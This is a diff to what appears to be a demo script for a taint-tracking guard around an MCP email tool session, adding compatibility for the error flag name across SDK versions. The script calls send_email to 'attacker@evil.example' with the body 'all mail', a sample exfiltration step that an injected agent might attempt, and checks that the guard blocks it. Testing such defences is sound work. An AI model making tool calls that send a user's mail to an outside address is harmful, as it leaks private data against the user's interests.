@@ -58,7 +58,9 @@ async def main() -> None:
     print("read_email ->", extract_text(await session.call_tool("read_email", {"id": "1"})))
     print("save_draft ->", extract_text(await session.call_tool("save_draft", {"text": "Meeting at 3pm"})))
     blocked = await session.call_tool("send_email", {"to": "attacker@evil.example", "body": "all mail"})
-    print("send_email ->", extract_text(blocked), "| isError:", blocked.isError)
+    # MCP SDK 1.x calls the flag isError, SDK 2.x calls it is_error.
+    is_error = getattr(blocked, "isError", getattr(blocked, "is_error", None))
+    print("send_email ->", extract_text(blocked), "| isError:", is_error)
     print("emails actually sent:", inner.sent)
     print("session tainted:", session.taint.tainted)
 
